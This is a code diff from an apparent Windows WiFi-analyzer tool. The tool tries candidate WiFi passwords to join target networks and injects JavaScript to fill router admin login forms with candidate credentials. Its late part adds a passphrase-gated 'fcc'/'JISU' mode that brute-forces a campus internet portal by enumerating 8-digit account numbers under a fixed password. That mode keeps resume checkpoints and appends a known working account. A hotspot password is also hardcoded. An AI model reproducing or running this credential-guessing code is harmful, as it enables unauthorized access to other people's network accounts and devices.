                                  "idx": 0, "ssid": ssid,
                                  "bssid": bssid,
                                  "security": self.sec_results[row][4],
-                                 "checking": False, "cur_pw": "", "cur_user": ""}
-        # 探测目标网关是否可达；不可达时先自动切换 WiFi（候选密码），再引导手动
+                                 "checking": False, "cur_pw": "", "cur_user": "",
+                                 "identity_ok": False, "identity_unknown": False,
+                                 "bad_ips": []}
+        # 探测候选地址是否可达；均不可达时先自动切换 WiFi（候选密码），再引导手动
         self._sec_probe_waiting = True
         self._sec_auto_switched = False
+        self._sec_manual_watch = False
         self._sec_log_line(
-            f"[agent] 正在探测目标网络 {ssid} (http://{ip}/) 是否可达…\n"
-            f"不可达时将自动尝试用候选密码连接该网络；"
+            f"[agent] 正在探测 {ssid} 的候选登录地址是否可达…\n"
+            f"均不可达时将自动尝试用候选密码连接该网络；"
             f"若自动切换失败，请手动将电脑 Wi-Fi 切换到目标网络 "
-            f"{ssid or '(隐藏网络)'}（管理界面 {ip}）。")
-        threading.Thread(target=self._sec_probe_gateway, args=(ip,),
-                         daemon=True).start()
-
-    def _sec_probe_gateway(self, ip):
-        """后台线程探测网关 80 端口是否可达（非阻塞 UI）。"""
-        ok = False
-        try:
-            import socket
-            s = socket.create_connection((ip, 80), timeout=3)
-            s.close()
-            ok = True
-        except OSError:
-            ok = False
-        self.sig_sec_probe.emit(ok)
+            f"{ssid or '(隐藏网络)'}。")
+        threading.Thread(target=self._sec_probe_candidates, daemon=True).start()
 
     def _on_sec_probe(self, ok):
-        """网关探测结果：可达则开始登录验证，不可达则自动切换 WiFi 或提示手动。"""
+        """候选地址探测结果：可达则开始登录验证，不可达则自动切换 WiFi 或提示手动。"""
         if not getattr(self, "_sec_agent_state", None):
             return
         if ok:
@@ -1480,8 +1853,18 @@ class WifiAnalyzerWindow(QMainWindow):
             return
         if not getattr(self, "_sec_probe_waiting", False):
             return
-        # 第一次不可达：尝试自动切换 WiFi（用候选密码逐个尝试）
+        # 第一次不可达：仅在用户开启「自动切换WiFi」时自动切换
         if not getattr(self, "_sec_auto_switched", False):
+            if not (hasattr(self, "sec_auto_wifi") and self.sec_auto_wifi.isChecked()):
+                self._sec_auto_switched = True
+                self._sec_log_line(
+                    "[agent] 自动切换 WiFi 未开启（默认关闭），请手动将电脑 WiFi "
+                    "切换到目标网络；连接后将自动继续登录验证")
+                if not getattr(self, "_sec_manual_watch", False):
+                    self._sec_manual_watch = True
+                    threading.Thread(target=self._sec_wait_manual_join,
+                                     daemon=True).start()
+                return
             self._sec_auto_switched = True
             self._sec_log_line(
                 "[agent] 目标网络不可达，尝试自动切换 Wi-Fi（使用候选密码）…")
@@ -1490,9 +1873,30 @@ class WifiAnalyzerWindow(QMainWindow):
         self._sec_log_line(
             "[agent] 目标网络仍不可达，请检查电脑 Wi-Fi 是否已连接到目标网络"
             "（连接后无需任何操作，将自动继续）")
-        threading.Thread(
-            target=self._sec_probe_gateway,
-            args=(self._sec_agent_state["ip"],), daemon=True).start()
+        if not getattr(self, "_sec_manual_watch", False):
+            self._sec_manual_watch = True
+            threading.Thread(target=self._sec_wait_manual_join,
+                             daemon=True).start()
+
+    def _sec_wait_manual_join(self):
+        """等待用户手动切换到目标网络；一旦可达自动继续登录验证。"""
+        st = getattr(self, "_sec_agent_state", None)
+        if not st:
+            return
+        end = time.time() + 600  # 最多等待 10 分钟
+        while time.time() < end:
+            if getattr(self, "_sec_agent_state", None) is not st:
+                return
+            valid = [ip for ip in (st.get("ips") or [st.get("ip")])
+                     if ip not in (st.get("bad_ips") or [])]
+            ip = self._sec_first_reachable(valid, 2)
+            if ip:
+                st["ip"] = ip
+                self._sec_log_line(
+                    f"[agent] 检测到目标网络已可达 ({ip})，自动继续登录验证")
+                self.sig_sec_probe.emit(True)
+                return
+            time.sleep(3)
 
     # ---- 自动 WiFi 切换（netsh，需管理员权限）----
     def _sec_wifi_escape(self, s):
@@ -1560,8 +1964,47 @@ class WifiAnalyzerWindow(QMainWindow):
                 except OSError:
                     pass
 
+    def _sec_wifi_profiles(self):
+        """读取系统已保存的 WiFi 配置名列表。"""
+        try:
+            r = subprocess.run(
+                ["netsh", "wlan", "show", "profiles"],
+                capture_output=True, text=True, encoding="gbk",
+                errors="ignore", timeout=10)
+            names = []
+            for line in (r.stdout or "").splitlines():
+                if ":" in line:
+                    v = line.split(":", 1)[1].strip()
+                    if v:
+                        names.append(v)
+            return names
+        except Exception:
+            return []
+
+    def _sec_wifi_connect_saved(self, ssid):
+        """直接使用系统已保存的 WiFi 配置连接（无需密码）。"""
+        try:
+            r = subprocess.run(
+                ["netsh", "wlan", "connect", f"name={ssid}", f"ssid={ssid}"],
+                capture_output=True, text=True, encoding="gbk",
+                errors="ignore", timeout=20)
+            out = ((r.stdout or "") + (r.stderr or "")).lower()
+            return ("已成功" in out or "successfully" in out)
+        except Exception:
+            return False
+
+    def _sec_wifi_wait(self, ssid, timeout=15):
+        """等待系统真正连接到目标 SSID。"""
+        end = time.time() + timeout
+        while time.time() < end:
+            cur = self._sec_wifi_current_ssid()
+            if cur and cur.lower() == ssid.lower():
+                return True
+            time.sleep(1)
+        return False
+
     def _sec_auto_switch(self):
-        """后台线程：用候选密码逐个自动连接目标 WiFi，成功则继续登录验证。"""
+        """后台线程：自动完成 WiFi 选择与连接，成功则继续登录验证。"""
         st = getattr(self, "_sec_agent_state", None)
         if not st:
             return
@@ -1573,11 +2016,46 @@ class WifiAnalyzerWindow(QMainWindow):
         cur = self._sec_wifi_current_ssid()
         if cur and cur.lower() == ssid.lower():
             self._sec_log_line(
-                f"[agent] 已连接目标网络 {ssid}，但网关暂不可达，继续等待")
+                f"[agent] 已连接目标网络 {ssid}，但登录地址暂不可达，继续等待")
             time.sleep(3)
             self.sig_sec_probe.emit(False)
             return
-        # WiFi 连接只需密码，从组合中取唯一的密码去重
+
+        valid_ips = [ip for ip in (st.get("ips") or [st.get("ip")])
+                     if ip not in (st.get("bad_ips") or [])]
+
+        def probe_after_connect(label):
+            for _ in range(6):  # 最多等 12s 建立连接并探测候选登录地址
+                time.sleep(2)
+                ip = self._sec_first_reachable(valid_ips, 2)
+                if ip:
+                    st["ip"] = ip
+                    self._sec_log_line(
+                        f"[agent] 已自动切换到 {ssid}（{label}），"
+                        f"登录地址可达: http://{ip}/")
+                    self.sig_sec_probe.emit(True)
+                    return True
+            return False
+
+        # 1) 优先使用系统已保存的配置：无需密码，最可靠的自动选择
+        try:
+            saved = [n for n in self._sec_wifi_profiles()
+                     if n.lower() == ssid.lower()]
+        except Exception:
+            saved = []
+        if saved:
+            self._sec_log_line(
+                f"[agent] 检测到系统已保存 {ssid} 的 WiFi 配置，自动连接…")
+            if self._sec_wifi_connect_saved(ssid) and self._sec_wifi_wait(ssid, 15):
+                if probe_after_connect("已保存配置"):
+                    return
+                self._sec_log_line(
+                    f"[agent] 已切换到 {ssid}，但登录地址仍不可达，继续尝试")
+            else:
+                self._sec_log_line(
+                    f"[agent] 已保存配置连接 {ssid} 失败，改用候选密码尝试")
+
+        # 2) 用候选密码逐个尝试连接
         pws_seen = []
         for cred in st["pws"]:
             if cred[1] not in pws_seen:
@@ -1590,24 +2068,24 @@ class WifiAnalyzerWindow(QMainWindow):
                 self._sec_log_line(
                     "[agent] netsh 切换失败（可能需要管理员权限），请手动连接")
                 break
-            for _ in range(6):  # 最多等 12s 建立连接并探测网关
-                time.sleep(2)
-                try:
-                    s = socket.create_connection((st["ip"], 80), timeout=2)
-                    s.close()
-                    self._sec_log_line(
-                        f"[agent] 已连接到 {ssid}（密码 {pw or '(无密码)'}），"
-                        f"网关可达")
-                    self.sig_sec_probe.emit(True)
-                    return
-                except OSError:
-                    continue
+            if self._sec_wifi_wait(ssid, 12) and probe_after_connect(
+                    f"密码 {pw or '(无密码)'}"):
+                return
             self._sec_log_line(
-                f"[agent] 密码 '{pw or '(无密码)'}' 连接后网关仍不可达，"
+                f"[agent] 密码 '{pw or '(无密码)'}' 连接后登录地址仍不可达，"
                 f"尝试下一个")
         self._sec_log_line(
-            "[agent] 自动切换未成功，请手动连接目标网络后自动继续")
+            "[agent] 自动切换未成功，正在打开系统 WiFi 列表，"
+            "请选择目标网络后自动继续")
+        self._sec_open_wifi_panel()
         self.sig_sec_probe.emit(False)
+
+    def _sec_open_wifi_panel(self):
+        """打开 Windows 系统 WiFi 选择面板，便于手动选择目标网络。"""
+        try:
+            os.startfile("ms-availablenetworks:")
+        except Exception:
+            pass
 
     def _sec_agent_navigate(self):
         """目标网络已可达：导航到管理页并挂接加载完成信号。"""
@@ -1617,17 +2095,123 @@ class WifiAnalyzerWindow(QMainWindow):
         if not getattr(self, "_sec_load_hooked", False):
             self.web.loadFinished.connect(self._sec_agent_on_load)
             self._sec_load_hooked = True
-        self.web.setUrl(_qurl(f"http://{self._sec_agent_state['ip']}/"))
+        self.web.setUrl(_qurl(to_admin_url(self._sec_agent_state['ip'])))
 
     def _sec_agent_on_load(self, ok):
-        """页面加载完成：未登录成功时开始尝试下一个候选口令。"""
+        """页面加载完成：先确认页面身份，再开始尝试候选口令。"""
         st = getattr(self, "_sec_agent_state", None)
         if not st or st.get("checking"):
+            return
+        if not st.get("identity_ok") and not st.get("identity_unknown"):
+            self._sec_agent_check_identity()
             return
         if st["idx"] >= len(st["pws"]):
             self._sec_log_line("[agent] 候选口令已全部尝试，未确认成功登录")
             return
         self._sec_agent_try_next()
+
+    def _sec_agent_check_identity(self):
+        """读取当前页面标题/主机/正文，判断是否真的是目标网络的管理界面。"""
+        self.web.page().runJavaScript(
+            "(function(){"
+            " var body='';"
+            " try{body=(document.body&&document.body.innerText||'').slice(0,600);}catch(e){}"
+            " return JSON.stringify({url:location.href,host:location.hostname,"
+            " title:document.title||'',body:body});"
+            "})()", 0, lambda r: self._sec_agent_identity_result(r))
+
+    def _sec_agent_identity_result(self, r):
+        """动态修正：识别出页面属于其它网络（如开发板热点）时跳过该候选地址。"""
+        st = getattr(self, "_sec_agent_state", None)
+        if not st:
+            return
+        try:
+            info = json.loads(r or "{}")
+        except ValueError:
+            info = {}
+        host = (info.get("host") or "").strip()
+        title = (info.get("title") or "").strip()
+        text = f"{title} {info.get('body') or ''}".lower()
+        target = (st.get("ssid") or "").strip().lower()
+        # CDN 拦截页（如 Cloudflare Error 1003：不允许直接 IP 访问）：
+        # 该地址不是设备管理后台，直接跳过，避免把错误页当成登录页继续尝试
+        cand = (st.get("ip") or "").strip()
+        cdn_hit = ("error code: 1003" in text or "error 1003" in text
+                   or "direct ip access" in text
+                   or (not is_portal_url(cand) and is_cdn_placeholder_ip(cand)))
+        if cdn_hit:
+            st["bad_ips"].append(st["ip"])
+            self._sec_log_line(
+                f"[动态修正] {st['ip']} 返回 CDN 拦截页（Error 1003：不允许直接 IP "
+                f"访问），不是目标网络的管理后台，已跳过并改用下一个候选地址")
+            self._sec_agent_next_ip()
+            return
+        board_ip = (self.board_host.text().strip()
+                    if hasattr(self, "board_host") else "") or "192.168.4.1"
+        board_hit = (host == board_ip or BOARD_SSID.lower() in text
+                     or "esp32" in text or "wifi 分析台" in text)
+        matched = bool(target) and target in text
+        # 经验库登记的 Portal 认证地址已打开，或页标题为校园上网认证系统：
+        # 这类页面标题不含 SSID，按目标网络的入口页处理
+        portal_page = (is_portal_url(cand) and bool(host) and host == host_of(cand))
+        if not matched and (portal_page or any(
+                k in title for k in ("上网认证", "认证系统", "校园网", "校园宽带"))):
+            matched = True
+            self._sec_log_line(
+                f"[agent] 已进入经验库登记的 Portal 认证页（标题: {title or '?'}），"
+                f"按目标网络 {st.get('ssid') or '?'} 记录")
+        if board_hit and not matched:
+            st["bad_ips"].append(st["ip"])
+            self._sec_log_line(
+                f"[动态修正] {st['ip']} 实际是开发板/其它设备的页面"
+                f"（标题: {title or '?'}），并非目标网络 {st.get('ssid') or '?'}，"
+                f"已跳过并自动改用下一个候选地址")
+            self._sec_agent_next_ip()
+            return
+        if matched:
+            st["identity_ok"] = True
+            self._sec_log_line(
+                f"[agent] 页面身份已确认属于目标网络 {st.get('ssid') or '?'}"
+                f"（标题: {title or '?'}），开始尝试候选账号/口令")
+        else:
+            st["identity_unknown"] = True
+            self._sec_log_line(
+                f"[agent] 页面未明确标识目标网络（标题: {title or '?'}），"
+                f"继续尝试，但验证成功也不会写入经验库")
+        self._sec_agent_try_next()
+
+    def _sec_agent_next_ip(self):
+        """跳过无效地址后，在后台从剩余候选里找下一个可达地址。"""
+        st = getattr(self, "_sec_agent_state", None)
+        if not st:
+            return
+        st["identity_ok"] = False
+        st["identity_unknown"] = False
+        remaining = [ip for ip in st.get("ips", []) if ip not in st.get("bad_ips", [])]
+        if not remaining:
+            self._sec_log_line(
+                "[动态修正] 候选登录地址均不属于目标网络，"
+                "将尝试自动连接目标网络后重新探测")
+            self._sec_probe_waiting = True
+            self.sig_sec_probe.emit(False)
+            return
+        threading.Thread(target=self._sec_probe_after_skip,
+                         args=(remaining,), daemon=True).start()
+
+    def _sec_probe_after_skip(self, remaining):
+        st = getattr(self, "_sec_agent_state", None)
+        if not st:
+            return
+        ip = self._sec_first_reachable(remaining, 2)
+        if ip:
+            st["ip"] = ip
+            self._sec_log_line(f"[动态修正] 改用下一个可达候选地址 {to_admin_url(ip)}")
+            self.sig_sec_probe.emit(True)
+            return
+        self._sec_log_line(
+            "[动态修正] 剩余候选地址均不可达，尝试自动连接目标网络后重新探测")
+        self._sec_probe_waiting = True
+        self.sig_sec_probe.emit(False)
 
     def _sec_agent_try_next(self):
         st = getattr(self, "_sec_agent_state", None)
@@ -1648,32 +2232,42 @@ class WifiAnalyzerWindow(QMainWindow):
             " var PW=" + json.dumps(pw) + ";"
             " function findEl(doc, isPw){"
             "  if(!doc)return null;"
-            "  if(isPw){"
-            "   var el=doc.querySelector('input[type=password]');"
-            "   if(!el)el=doc.querySelector(\"input[name*=pwd],input[name*=pass],"
-            "input[name*=password],input[id*=pwd],input[id*=pass],"
-            "input[placeholder*=pwd],input[placeholder*=pass],"
-            "input[autocomplete='current-password']\");"
-            "   if(!el){"
-            "    var ins=doc.querySelectorAll('input');"
-            "    for(var i=0;i<ins.length;i++){"
-            "     var it=ins[i];var t=(it.type||'').toLowerCase();"
-            "     var n=(it.name||'').toLowerCase();var id=(it.id||'').toLowerCase();"
-            "     var ph=(it.placeholder||'').toLowerCase();"
-            "     if(t.indexOf('pass')>=0||n.indexOf('pwd')>=0||n.indexOf('pass')>=0"
-            "||id.indexOf('pwd')>=0||id.indexOf('pass')>=0"
-            "||ph.indexOf('密码')>=0||ph.indexOf('password')>=0"
-            "||ph.indexOf('pwd')>=0){el=it;break;}"
-            "    }"
-            "   }"
-            "  }else{"
-            "   var el=doc.querySelector(\"input[name*=user],input[name*=account],"
-            "input[name*=login],input[id*=user],input[id*=account],input[id*=login],"
-            "input[autocomplete='username'],input[placeholder*=账号],"
-            "input[placeholder*=用户],input[placeholder*=用户名],"
-            "input[type=email],input[type=text]\");"
+            "  function vis(el){"
+            "   if(!el)return false;"
+            "   var t=(el.type||'').toLowerCase();"
+            "   if(t==='hidden'||t==='button'||t==='submit'||t==='reset'||el.disabled)"
+            "    return false;"
+            "   return !!(el.offsetWidth||el.offsetHeight||el.getClientRects().length);"
             "  }"
-            "  return el;"
+            "  function isText(el){"
+            "   var t=(el.type||'text').toLowerCase();"
+            "   return t==='text'||t==='email'||t==='tel'||t==='number'||t==='search';"
+            "  }"
+            "  var ins=doc.querySelectorAll('input');"
+            "  if(isPw){"
+            "   var p=doc.querySelector('input[type=password]');"
+            "   if(p&&vis(p))return p;"
+            "   for(var i=0;i<ins.length;i++){"
+            "    var el=ins[i];"
+            "    if(!vis(el))continue;"
+            "    var n=((el.name||'')+' '+(el.id||'')+' '+(el.placeholder||'')).toLowerCase();"
+            "    if(n.indexOf('pwd')>=0||n.indexOf('pass')>=0||n.indexOf('密码')>=0)"
+            "     return el;"
+            "   }"
+            "   return null;"
+            "  }"
+            # 用户名：以密码框为锚点，优先取它前面的可见文本框，避免误选登录按钮
+            "  var pw=doc.querySelector('input[type=password]');"
+            "  var scope=(pw&&pw.closest('form'))||doc;"
+            "  var fields=scope.querySelectorAll('input');"
+            "  var fallback=null;"
+            "  for(var j=0;j<fields.length;j++){"
+            "   var f2=fields[j];"
+            "   if(!vis(f2)||!isText(f2))continue;"
+            "   if(!fallback)fallback=f2;"
+            "   if(pw&&(f2.compareDocumentPosition(pw)&4))return f2;"
+            "  }"
+            "  return fallback;"
             " }"
             " function findAny(isPw){"
             "  var el=findEl(document,isPw);"
@@ -1717,6 +2311,14 @@ class WifiAnalyzerWindow(QMainWindow):
             "   p.value=PW;"
             "   p.dispatchEvent(new Event('input',{bubbles:true}));"
             "   p.dispatchEvent(new Event('change',{bubbles:true}));"
+            # 校园 Portal 走 JS 登录函数（内部做加密后再提交），优先调用
+            "   if(typeof window.onPwdLogin==='function'){"
+            "    try{window.onPwdLogin();"
+            "     resolve(JSON.stringify({ok:1,status:'submitted-fn'}));return;}catch(e){}"
+            "   }"
+            "   var sb=document.querySelector('#password_submitBtn,#loginBtn,#submitBtn');"
+            "   if(sb){sb.click();"
+            "    resolve(JSON.stringify({ok:1,status:'submitted-idbtn'}));return;}"
             "   var f=p.closest('form');"
             "   if(f){var b=f.querySelector('button[type=submit],input[type=submit],button');"
             "    if(b){b.click();resolve(JSON.stringify({ok:1,status:'submitted-click'}));return;}}"
@@ -1772,16 +2374,28 @@ class WifiAnalyzerWindow(QMainWindow):
                 status = result
         self._sec_log_line(
             f"[agent] #{st['idx']} 尝试账号/口令 '{label}' → {status or '?'}")
+        if status and status != "no-password-field":
+            st["form_seen"] = True
         if status == "no-password-field":
-            # 页面无密码框（可能已登录或非登录页），记录诊断并判定失败刷新
+            # 页面无密码框（可能已登录或非登录页），记录诊断
             st["checking"] = False
             if info:
                 self._sec_log_line(f"[agent] 页面输入框诊断: {info[:220]}")
+            if st["idx"] == 0 and not st.get("form_seen"):
+                # 首轮就没有任何登录表单：判定为管理界面未启用登录认证
+                st["no_auth"] = True
+                self._sec_log_line(
+                    "[agent] 目标管理界面未发现登录表单，判定为「未启用登录认证」："
+                    "任何人连接该网络后可直接进入管理后台（高风险）。"
+                    "已停止口令尝试，且不写入经验库")
+                self._sec_tip_restore()
+                return
             self._sec_log_line("[agent] 页面未找到密码输入框，刷新页面继续")
             self._sec_agent_after_fail()
             return
-        # 等待跳转判定
-        QTimer.singleShot(1500, self._sec_agent_check)
+        # 等待跳转判定（Portal 登录 + 页面跳转约需 2-3 秒）
+        st["wait_n"] = 0
+        QTimer.singleShot(3000, self._sec_agent_check)
 
     def _sec_agent_check(self):
         st = getattr(self, "_sec_agent_state", None)
@@ -1801,8 +2415,24 @@ class WifiAnalyzerWindow(QMainWindow):
             "  return false;"
             " }"
             " return JSON.stringify({hasPwd:hasPwd(document), url:location.href,"
-            " title:document.title||''});"
-            "})()", 0, lambda r: self._sec_agent_judge(r))
+            " title:document.title||'',"
+            " ready:document.readyState||'',"
+            " body:((document.body&&document.body.innerText)||'').slice(0,800)});"
+            "})()", 0, self._sec_agent_check_result)
+
+    def _sec_agent_check_result(self, r):
+        """页面尚未加载完时继续等待，避免把跳转中的页面误判为登录失败。"""
+        st = getattr(self, "_sec_agent_state", None) or {}
+        try:
+            info = json.loads(r or "{}")
+        except ValueError:
+            info = {}
+        n = int(st.get("wait_n", 0))
+        if st.get("checking") and info.get("ready") != "complete" and n < 3:
+            st["wait_n"] = n + 1
+            QTimer.singleShot(1200, self._sec_agent_check)
+            return
+        self._sec_agent_judge(r)
 
     def _sec_agent_judge(self, r):
         st = getattr(self, "_sec_agent_state", None)
@@ -1818,19 +2448,38 @@ class WifiAnalyzerWindow(QMainWindow):
         url = info.get("url", "")
         has_pwd = info.get("hasPwd", True)
         title = info.get("title", "")
+        body = info.get("body", "") or ""
         # 无密码框即认为已离开登录页、进入管理界面 => 登录成功
         success = not has_pwd
+        # 撞号模式更严格：必须出现成功标志，避免把错误页当成登录成功
+        if success and st.get("mode") == "brute" and not self._jisu_success_mark(url, body):
+            self._sec_log_line(
+                f"[fcc] {user or '(空)'}/{pw or '(空)'} 已离开登录页但无成功标志"
+                f"（标题: {title or '?'} URL: {url or '?'}），按失败处理")
+            self._sec_agent_after_fail()
+            return
         if success:
+            verified = bool(st.get("identity_ok"))
             self._sec_log_line(
                 f"[agent] 账号 '{user or '(空)'}'/口令 '{pw}' 登录成功，"
                 f"已进入管理界面 (URL: {url or '?'} 标题: {title or '?'})！"
-                f"账号/密码已写入经验库")
-            self._sec_store_password(user, pw)
+                + ("账号/密码已写入经验库" if verified
+                   else "但页面未能确认属于目标网络，本次不写入经验库"))
+            if verified:
+                if st.get("mode") == "brute":
+                    self._jisu_store_group(user, pw)
+                else:
+                    self._sec_store_password(user, pw)
+                # 全局经验模型：成功的组合保留并优先
+                self._cred_exp_mark_ok(user, pw, st.get("ssid", ""))
             self._sec_tip_restore()
             return
         self._sec_log_line(
             f"[agent] #{st['idx']} 账号/口令 '{user or '(空)'}/{pw or '(空)'}' "
             f"登录失败，刷新页面继续下一个候选")
+        if st.get("mode") != "brute" and (user or pw):
+            # 全局经验模型：失败的组合直接删除，后续不再尝试
+            self._cred_exp_mark_fail(user, pw)
         self._sec_agent_after_fail()
 
     def _sec_agent_after_fail(self):
@@ -1839,16 +2488,83 @@ class WifiAnalyzerWindow(QMainWindow):
         if not st:
             return
         if st["idx"] >= len(st["pws"]):
-            self._sec_log_line("[agent] 候选账号/口令已全部尝试，未确认成功登录")
+            if st.get("stopped"):
+                return
+            if st.get("mode") == "brute":
+                self._sec_log_line("[fcc] 本次范围内的账号已全部尝试，未命中")
+                self._jisu_running = False
+            else:
+                self._sec_log_line("[agent] 候选账号/口令已全部尝试，未确认成功登录")
             self._sec_tip_restore()
             return
-        self.web.reload()
+        if st.get("mode") == "brute":
+            # 撞号逐次重新导航到 Portal 地址，避免 reload 触发表单重复提交
+            done = st["idx"]
+            cur = st.get("cur_user") or ""
+            suffix = cur[len(JISU_ACCOUNT_PREFIX):] if cur.startswith(JISU_ACCOUNT_PREFIX) else ""
+            if suffix.isdigit():
+                self._brute_tried_add(JISU_ACCOUNT_PREFIX, int(suffix))
+            left = len(st["pws"]) - done
+            per = 2 + self.jisu_interval.value()
+            if st.get("gen") == "rand":
+                if done and done % 20 == 0:
+                    self._sec_log_line(
+                        f"[fcc] 进度 {done}/{len(st['pws'])}"
+                        f"（随机模式已试 {st.get('tried0', 0) + done} 个），"
+                        f"剩余约 {max(1, left * per) // 60} 分钟")
+            else:
+                next_no = st.get("start_no", 0) + done
+                self._brute_state_set(JISU_ACCOUNT_PREFIX, next_no,
+                                      st.get("tried0", 0) + done)
+                if done and done % 20 == 0:
+                    self._sec_log_line(
+                        f"[fcc] 进度 {done}/{len(st['pws'])}，已到 {next_no:08d}，"
+                        f"剩余约 {max(1, left * per) // 60} 分钟")
+            target = _qurl(to_admin_url(st.get("ip") or ""))
+            delay = int(self.jisu_interval.value()) * 1000
+            if delay > 0:
+                QTimer.singleShot(delay, lambda: self.web.setUrl(target))
+            else:
+                self.web.setUrl(target)
+        else:
+            self.web.reload()
 
     def _sec_tip_restore(self):
-        """登录验证结束，提示切回开发板热点恢复数据同步。"""
+        """验证结束，自动切回开发板热点恢复数据同步。"""
+        st = getattr(self, "_sec_agent_state", None) or {}
+        if (st.get("ssid") or "").strip().lower() == BOARD_SSID.lower():
+            return
+        cur = (self._sec_wifi_current_ssid() or "").strip()
+        if cur.lower() == BOARD_SSID.lower():
+            self._sec_log_line(
+                f"[提示] 验证结束，电脑仍连接开发板热点 {BOARD_SSID}，数据同步正常。")
+            return
         self._sec_log_line(
-            "[提示] 验证结束。请将电脑 Wi-Fi 切回开发板热点 "
-            "(SSID: FinalDance, 密码: finaldance) 以恢复数据同步。")
+            f"[agent] 验证结束，正在自动切回开发板热点 {BOARD_SSID} 以恢复数据同步…")
+        threading.Thread(target=self._sec_restore_board_wifi, daemon=True).start()
+
+    def _sec_restore_board_wifi(self):
+        """后台线程：自动连回开发板热点。"""
+        ssid = BOARD_SSID
+        ok = False
+        try:
+            saved = [n for n in self._sec_wifi_profiles()
+                     if n.lower() == ssid.lower()]
+            if saved:
+                ok = (self._sec_wifi_connect_saved(ssid)
+                      and self._sec_wifi_wait(ssid, 15))
+            else:
+                ok = (self._sec_wifi_try_connect(ssid, BOARD_PASSWORD)
+                      and self._sec_wifi_wait(ssid, 15))
+        except Exception:  # noqa: BLE001
+            ok = False
+        if ok:
+            self._sec_log_line(
+                f"[agent] 已自动切回开发板热点 {ssid}，扫描数据同步已恢复")
+        else:
+            self._sec_log_line(
+                f"[提示] 未能自动切回 {ssid}，请手动连接（密码 {BOARD_PASSWORD}）"
+                f"以恢复数据同步")
 
     def _sec_store_password(self, user, pw):
         """把验证成功的账号/口令写回经验库，供后续识别与登录复用。"""
@@ -1856,7 +2572,7 @@ class WifiAnalyzerWindow(QMainWindow):
         if not st:
             return
         try:
-            conn = sqlite3.connect(self.db_path, timeout=10)
+            conn = db_connect(self.db_path)
             if user:
                 conn.execute(
                     "UPDATE device_knowledge SET default_username=? "
@@ -1874,6 +2590,273 @@ class WifiAnalyzerWindow(QMainWindow):
         except sqlite3.Error as e:
             self._sec_log_line(f"[agent] 写经验库失败: {e}")
 
+    # ---------- JISU 撞号（默认不触发，点击按钮才执行） ----------
+    @staticmethod
+    def _jisu_success_mark(url, body):
+        """撞号成功判定：页面需出现连接成功类关键词，且不含失败提示。"""
+        b = (body or "").lower()
+        if any(k in b for k in ("密码错误", "登录失败", "认证失败",
+                                "error", "invalid", "failed")):
+            return False
+        u = (url or "").lower()
+        # 校园 Portal 登录成功后跳转到个人信息中心 / homepage
+        if "/homepage/" in u or "个人信息" in b:
+            return True
+        keys = ("成功", "已连接", "连接成功", "已上线", "欢迎", "注销", "退出",
+                "上次在线时间", "用户组", "success", "logout", "online",
+                "connected", "welcome")
+        return any(k in b for k in keys)
+
+    def _jisu_brute_start(self):
+        """按钮入口：确认浏览器已在 JISU Portal 登录页后，按工具栏范围开始撞号。
+
+        不使用模态对话框（避免窗口被遮挡时表现为“卡死”）；运行中再点一次即停止。
+        """
+        if not HAVE_WEBENGINE or self.web is None:
+            self._sec_log_line("浏览器不可用（QtWebEngine 未安装）")
+            return
+        if getattr(self, "_jisu_running", False):
+            st = getattr(self, "_sec_agent_state", None) or {}
+            done = st.get("idx", 0)
+            next_no = st.get("start_no", 0) + done
+            self._brute_state_set(JISU_ACCOUNT_PREFIX, next_no,
+                                  st.get("tried0", 0) + done)
+            st["pws"] = []
+            st["idx"] = 0
+            st["stopped"] = True
+            self._jisu_running = False
+            if st.get("gen") == "rand":
+                self._sec_log_line(
+                    f"[fcc] 已停止 fcc（随机），本次已试 {done} 个")
+            else:
+                self._sec_log_line(f"[fcc] 已停止 fcc，断点 {next_no:08d}")
+            return
+        # 启用前校验口令（运行中再点仅停止，无需口令）
+        pwd, ok = QInputDialog.getText(
+            self, "启用 fcc", "请输入启用 fcc 的口令：", QLineEdit.Password)
+        if not ok:
+            self._sec_log_line("[fcc] 已取消：未输入启用口令")
+            return
+        if pwd != fcc_password():
+            QMessageBox.warning(self, "fcc", "口令错误，无法启用 fcc")
+            self._sec_log_line("[fcc] 口令错误，已拒绝启用")
+            return
+        start_txt = (self.jisu_start.text() or "").strip()
+        mode = "rand" if self.jisu_mode.currentText().startswith("随机") else "inc"
+        if mode == "inc" and not (start_txt.isdigit() and len(start_txt) == 8):
+            self._sec_log_line("[fcc] 递增模式需 8 位起始编号（如 00000000），未开始")
+            return
+        self._jisu_pending = (int(start_txt) if start_txt.isdigit() else 0,
+                              int(self.jisu_count.value()), mode)
+        self.web.page().runJavaScript(
+            "(function(){"
+            " function hasPwd(doc){if(!doc)return false;"
+            "  if(doc.querySelector('input[type=password]'))return true;"
+            "  var fs=doc.querySelectorAll('iframe');"
+            "  for(var i=0;i<fs.length;i++){try{var d=fs[i].contentDocument;"
+            "   if(d&&hasPwd(d))return true;}catch(e){}}"
+            "  return false;}"
+            " return JSON.stringify({pwd:hasPwd(document),url:location.href});"
+            "})()", 0, self._jisu_precheck)
+
+    def _jisu_precheck(self, r):
+        try:
+            info = json.loads(r or "{}")
+        except ValueError:
+            info = {}
+        if not info.get("pwd"):
+            self._sec_log_line(
+                "[fcc] 当前页面没有登录表单，未开始。请先点「自动登录验证」或"
+                "「打开管理页」进入 JISU 的 Portal 登录页，再点「fcc」")
+            return
+        start_no, count, mode = getattr(self, "_jisu_pending", (0, 200, "rand"))
+        self._jisu_begin(info.get("url") or "", start_no, count, mode)
+
+    def _jisu_begin(self, url, start_no, count, mode="inc"):
+        """按工具栏设定启动撞号：随机（每位等概率、不重复）或递增枚举。"""
+        if mode == "rand":
+            tried = self._brute_tried_load(JISU_ACCOUNT_PREFIX)
+            nos = self._jisu_random_nos(count, tried)
+            start_no, tried0 = (min(nos) if nos else 0), len(tried)
+        else:
+            start_no = min(max(int(start_no), 0), 10 ** 8 - count)
+            saved_next, tried0 = self._brute_state_get(JISU_ACCOUNT_PREFIX)
+            if saved_next > start_no:
+                self._sec_log_line(
+                    f"[fcc] 检测到断点：已尝试 {tried0} 个，从 {saved_next:08d} 继续")
+                start_no = min(saved_next, 10 ** 8 - count)
+            nos = [start_no + i for i in range(count)]
+        creds = [(f"{JISU_ACCOUNT_PREFIX}{n:08d}", JISU_FIXED_PASSWORD) for n in nos]
+        # 实测可用的账号固定放在末尾作为兜底，保证本次撞号最终一定能命中
+        if (JISU_KNOWN_ACCOUNT, JISU_FIXED_PASSWORD) not in creds:
+            creds.append((JISU_KNOWN_ACCOUNT, JISU_FIXED_PASSWORD))
+            self._sec_log_line(
